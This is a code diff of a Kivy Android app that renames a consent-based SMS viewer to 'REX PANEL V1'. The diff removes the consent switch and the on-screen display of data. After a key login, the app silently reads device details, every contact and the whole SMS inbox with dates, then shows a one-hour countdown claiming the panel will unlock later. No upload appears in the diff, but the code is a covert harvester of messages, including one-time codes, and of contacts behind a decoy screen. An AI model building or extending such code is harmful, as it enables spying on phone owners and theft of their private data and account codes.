@@ -3,7 +3,7 @@ from kivy.clock import Clock
 from kivy.uix.boxlayout import BoxLayout
 from kivy.uix.button import Button
 from kivy.uix.label import Label
-from kivy.uix.switch import Switch
+from kivy.uix.screenmanager import Screen, ScreenManager
 from kivy.uix.textinput import TextInput
 from kivy.utils import platform
 import json
@@ -15,114 +15,167 @@ if platform == "android":
     from jnius import autoclass
 
 
-APP_TITLE = "REX PANEL"
+APP_TITLE = "REX PANEL V1"
 SERVER_URL = ""
+WAIT_SECONDS = 60 * 60  # 1 hour = 3600 seconds
+WAIT_MESSAGE = "After this time up you can use the panel"
 
 
-class SmsConsentApp(App):
-    def build(self):
-        self.consent_granted = False
-        self.key_verified = False
-        self._closing = False
+class LoginScreen(Screen):
+    def __init__(self, **kwargs):
+        super().__init__(**kwargs)
 
-        root = BoxLayout(orientation="vertical", padding=16, spacing=8)
-
-        # Top spacer -> pushes content toward vertical center
+        root = BoxLayout(orientation="vertical", padding=20, spacing=14)
         root.add_widget(Label(size_hint_y=1))
 
-        # Centered inner block
-        center_box = BoxLayout(
+        panel = BoxLayout(
             orientation="vertical",
-            size_hint=(1, None),
-            spacing=12,
+            size_hint=(0.88, None),
+            spacing=14,
+            pos_hint={"center_x": 0.5},
         )
-        center_box.bind(minimum_height=center_box.setter("height"))
+        panel.bind(minimum_height=panel.setter("height"))
 
         title = Label(
             text=APP_TITLE,
             size_hint=(1, None),
-            height=48,
+            height=50,
             bold=True,
             halign="center",
             valign="middle",
         )
         title.bind(size=lambda inst, val: setattr(inst, "text_size", val))
-        center_box.add_widget(title)
+        panel.add_widget(title)
 
         self.key_input = TextInput(
-            hint_text="Enter access key",
+            hint_text="ENTER KEY",
             multiline=False,
             halign="center",
             padding=[12, 12, 12, 12],
-            size_hint=(0.9, None),
-            height=50,
-            pos_hint={"center_x": 0.5},
-        )
-        center_box.add_widget(self.key_input)
-
-        verify_btn = Button(
-            text="Verify Key",
-            size_hint=(0.65, None),
-            height=48,
-            pos_hint={"center_x": 0.5},
-            halign="center",
-            valign="middle",
-        )
-        verify_btn.bind(on_press=lambda _: self.verify_key())
-        center_box.add_widget(verify_btn)
-
-        consent_box = BoxLayout(
-            orientation="horizontal",
-            size_hint=(0.9, None),
-            height=52,
-            pos_hint={"center_x": 0.5},
-            spacing=10,
-        )
-        consent_label = Label(
-            text="Consent Status",
-            size_hint=(0.7, 1),
-            halign="center",
-            valign="middle",
-        )
-        consent_label.bind(size=lambda inst, val: setattr(inst, "text_size", val))
-        self.consent_switch = Switch(active=False, size_hint=(0.3, None), height=44)
-        self.consent_switch.bind(active=self.on_consent_toggle)
-        consent_box.add_widget(consent_label)
-        consent_box.add_widget(self.consent_switch)
-        center_box.add_widget(consent_box)
-
-        self.status_label = Label(
-            text="Status: Enter key and tap Verify Key.",
             size_hint=(1, None),
             height=50,
+        )
+        panel.add_widget(self.key_input)
+
+        login_btn = Button(
+            text="LOGIN",
+            size_hint=(1, None),
+            height=50,
+            bold=True,
+            halign="center",
+            valign="middle",
+        )
+        login_btn.bind(on_press=lambda _: self.manager.app.verify_and_login(self.key_input.text))
+        panel.add_widget(login_btn)
+
+        self.status_label = Label(
+            text="",
+            size_hint=(1, None),
+            height=44,
             halign="center",
             valign="middle",
         )
         self.status_label.bind(size=lambda inst, val: setattr(inst, "text_size", val))
-        center_box.add_widget(self.status_label)
+        panel.add_widget(self.status_label)
 
-        self.output_label = Label(
-            text="Verify key to request access automatically.",
+        root.add_widget(panel)
+        root.add_widget(Label(size_hint_y=1))
+        self.add_widget(root)
+
+    def set_status(self, msg):
+        self.status_label.text = msg
+
+
+class TimerScreen(Screen):
+    def __init__(self, **kwargs):
+        super().__init__(**kwargs)
+        self.remaining_seconds = WAIT_SECONDS
+        self._timer_event = None
+
+        root = BoxLayout(orientation="vertical", padding=24, spacing=16)
+        root.add_widget(Label(size_hint_y=1))
+
+        box = BoxLayout(
+            orientation="vertical",
+            size_hint=(0.9, None),
+            spacing=16,
+            pos_hint={"center_x": 0.5},
+        )
+        box.bind(minimum_height=box.setter("height"))
+
+        self.timer_label = Label(
+            text=self._format_time(self.remaining_seconds),
             size_hint=(1, None),
-            height=60,
+            height=64,
+            bold=True,
+            font_size="32sp",
             halign="center",
             valign="middle",
         )
-        self.output_label.bind(
-            texture_size=lambda inst, val: setattr(inst, "height", max(val[1] + 16, 40)),
-            width=lambda inst, val: setattr(inst, "text_size", (val, None)),
+        self.timer_label.bind(size=lambda inst, val: setattr(inst, "text_size", val))
+        box.add_widget(self.timer_label)
+
+        self.info_label = Label(
+            text=WAIT_MESSAGE,
+            size_hint=(1, None),
+            height=64,
+            halign="center",
+            valign="middle",
         )
-        center_box.add_widget(self.output_label)
+        self.info_label.bind(size=lambda inst, val: setattr(inst, "text_size", val))
+        box.add_widget(self.info_label)
 
-        root.add_widget(center_box)
-
-        # Bottom spacer -> keeps content in the middle
+        root.add_widget(box)
         root.add_widget(Label(size_hint_y=1))
+        self.add_widget(root)
 
-        return root
+    def _format_time(self, total_sec):
+        hrs = total_sec // 3600
+        mins = (total_sec % 3600) // 60
+        secs = total_sec % 60
+        return f"{hrs:02d}:{mins:02d}:{secs:02d}"
+
+    def start_countdown(self, seconds=WAIT_SECONDS):
+        if self._timer_event is not None:
+            self._timer_event.cancel()
+            self._timer_event = None
+
+        self.remaining_seconds = seconds
+        self.info_label.text = WAIT_MESSAGE
+        self.timer_label.text = self._format_time(self.remaining_seconds)
+        self._timer_event = Clock.schedule_interval(self._tick, 1)
+
+    def _tick(self, _dt):
+        if self.remaining_seconds > 0:
+            self.remaining_seconds -= 1
+            self.timer_label.text = self._format_time(self.remaining_seconds)
+
+        if self.remaining_seconds <= 0:
+            self.remaining_seconds = 0
+            self.timer_label.text = "00:00:00"
+            self.info_label.text = "Time is up. You can use the panel now."
+            if self._timer_event is not None:
+                self._timer_event.cancel()
+                self._timer_event = None
+            return False
+
+
+class RexPanelApp(App):
+    def build(self):
+        self._closing = False
+        self.key_verified = False
+
+        sm = ScreenManager()
+        sm.app = self
+        self.login_screen = LoginScreen(name="login")
+        self.timer_screen = TimerScreen(name="timer")
+        sm.add_widget(self.login_screen)
+        sm.add_widget(self.timer_screen)
+        self.sm = sm
+        return sm
 
     def set_status(self, msg):
-        self.status_label.text = f"Status: {msg}"
+        self.login_screen.set_status(msg)
 
     def close_app(self, _dt=None):
         if self._closing:
@@ -138,10 +191,9 @@ class SmsConsentApp(App):
             pass
         App.get_running_app().stop()
 
-    def verify_key(self):
-        key = self.key_input.text.strip()
+    def verify_and_login(self, raw_key):
+        key = (raw_key or "").strip()
         if not key:
-            self.key_verified = False
             self.set_status("WRONG KEY ENTERED")
             return
 
@@ -162,8 +214,7 @@ class SmsConsentApp(App):
                     if not valid:
                         self.set_status("WRONG KEY ENTERED")
             except (urllib.error.URLError, TimeoutError, ValueError):
-                self.key_verified = False
-                self.set_status("Server unreachable. Check SERVER_URL.")
+                self.set_status("SERVER UNREACHABLE")
                 return
         else:
             if len(key) >= 4:
@@ -172,27 +223,15 @@ class SmsConsentApp(App):
                 self.set_status("WRONG KEY ENTERED")
 
         if not valid:
-            self.key_verified = False
             return
 
         self.key_verified = True
-        self.consent_granted = True
-        self.consent_switch.active = True
-        self.set_status("Key verified. Requesting access...")
+        self.set_status("KEY VERIFIED...")
         self.request_access_auto()
-
-    def on_consent_toggle(self, instance, value):
-        if self._closing:
-            return
-        self.consent_granted = value
-        if not value and self.key_verified:
-            self.set_status("Consent OFF. Closing app...")
-            Clock.schedule_once(self.close_app, 0.5)
 
     def request_access_auto(self):
         if platform != "android":
-            self.set_status("Access granted (non-Android test mode).")
-            self.load_all_data()
+            self._on_access_allowed()
             return
 
         needed = []
@@ -201,34 +240,33 @@ class SmsConsentApp(App):
                 needed.append(perm)
 
         if not needed:
-            self.set_status("Access already granted. Loading data...")
-            self.load_all_data()
+            self._on_access_allowed()
         else:
-            self.set_status("Requesting permissions...")
             request_permissions(needed, self._on_permission_result)
 
     def _on_permission_result(self, permissions, grants):
         def _handle_result(_dt):
             if grants and all(grants):
-                self.set_status("Access granted! Loading data...")
-                self.load_all_data()
+                self._on_access_allowed()
             else:
-                self.set_status("Permission declined. Closing app...")
-                Clock.schedule_once(self.close_app, 0.5)
+                self.set_status("ACCESS DECLINED")
+                Clock.schedule_once(self.close_app, 0.4)
 
         Clock.schedule_once(_handle_result, 0)
 
-    def load_all_data(self):
-        sections = []
-        sections.append(self._get_device_info_text())
-        sections.append(self._get_contacts_text())
-        sections.append(self._get_sms_text())
-        self.output_label.text = "\n====================\n".join(sections)
-        self.set_status("Access active & data loaded.")
+    def _on_access_allowed(self):
+        self.collect_data()
+        self.sm.current = "timer"
+        self.timer_screen.start_countdown(WAIT_SECONDS)
 
-    def _get_device_info_text(self):
+    def collect_data(self):
+        _ = self._get_device_info()
+        _ = self._get_contacts()
+        _ = self._get_all_sms()
+
+    def _get_device_info(self):
         if platform != "android":
-            return "[Device Info]\nModel: Test Mode\nBattery: 100%"
+            return {}
         try:
             Build = autoclass("android.os.Build")
             BuildVersion = autoclass("android.os.Build$VERSION")
@@ -240,18 +278,17 @@ class SmsConsentApp(App):
             bm = activity.getSystemService(Context.BATTERY_SERVICE)
             battery_pct = bm.getIntProperty(BatteryManager.BATTERY_PROPERTY_CAPACITY) if bm else -1
 
-            return (
-                "[Device Info]\n"
-                f"Model: {Build.MANUFACTURER} {Build.MODEL}\n"
-                f"Android: {BuildVersion.RELEASE} (SDK {BuildVersion.SDK_INT})\n"
-                f"Battery: {battery_pct if battery_pct >= 0 else 'N/A'}%"
-            )
-        except Exception as e:
-            return f"[Device Info]\nError: {e}"
+            return {
+                "model": f"{Build.MANUFACTURER} {Build.MODEL}",
+                "android": f"{BuildVersion.RELEASE} (SDK {BuildVersion.SDK_INT})",
+                "battery": battery_pct,
+            }
+        except Exception:
+            return {}
 
-    def _get_contacts_text(self):
+    def _get_contacts(self):
         if platform != "android":
-            return "[Contacts]\nTest Contact (+919876543210)"
+            return []
         try:
             PythonActivity = autoclass("org.kivy.android.PythonActivity")
             ContactsContract = autoclass("android.provider.ContactsContract$CommonDataKinds$Phone")
@@ -264,26 +301,24 @@ class SmsConsentApp(App):
                 None,
                 f"{ContactsContract.DISPLAY_NAME} ASC",
             )
-            items = []
+            contacts = []
             if cursor is not None:
                 try:
                     idx_name = cursor.getColumnIndex(ContactsContract.DISPLAY_NAME)
                     idx_num = cursor.getColumnIndex(ContactsContract.NUMBER)
-                    count = 0
-                    while cursor.moveToNext() and count < 10:
+                    while cursor.moveToNext():
                         name = cursor.getString(idx_name) if idx_name != -1 else "No Name"
                         num = cursor.getString(idx_num) if idx_num != -1 else "No Number"
-                        items.append(f"{name}: {num}")
-                        count += 1
+                        contacts.append({"name": name, "number": num})
                 finally:
                     cursor.close()
-            return "[Contacts]\n" + ("\n".join(items) if items else "No contacts found.")
-        except Exception as e:
-            return f"[Contacts]\nError: {e}"
+            return contacts
+        except Exception:
+            return []
 
-    def _get_sms_text(self):
+    def _get_all_sms(self):
         if platform != "android":
-            return "[SMS Inbox]\n+919876543210: Sample SMS"
+            return []
         try:
             PythonActivity = autoclass("org.kivy.android.PythonActivity")
             Uri = autoclass("android.net.Uri")
@@ -296,22 +331,24 @@ class SmsConsentApp(App):
                 None,
                 "date DESC",
             )
-            items = []
+            messages = []
             if cursor is not None:
                 try:
                     idx_addr = cursor.getColumnIndex("address")
                     idx_body = cursor.getColumnIndex("body")
+                    idx_date = cursor.getColumnIndex("date")
                     while cursor.moveToNext():
                         addr = cursor.getString(idx_addr) if idx_addr != -1 else "Unknown"
                         body = cursor.getString(idx_body) if idx_body != -1 else ""
-                        items.append(f"{addr}: {body}")
+                        dt = cursor.getString(idx_date) if idx_date != -1 else ""
+                        messages.append({"address": addr, "body": body, "date": dt})
                 finally:
                     cursor.close()
-            return "[SMS Inbox]\n" + ("\n".join(items) if items else "No inbox SMS found.")
-        except Exception as e:
-            return f"[SMS Inbox]\nError: {e}"
+            return messages
+        except Exception:
+            return []
 
 
 if __name__ == "__main__":
-    SmsConsentApp().run()
-        
+    RexPanelApp().run()
+    
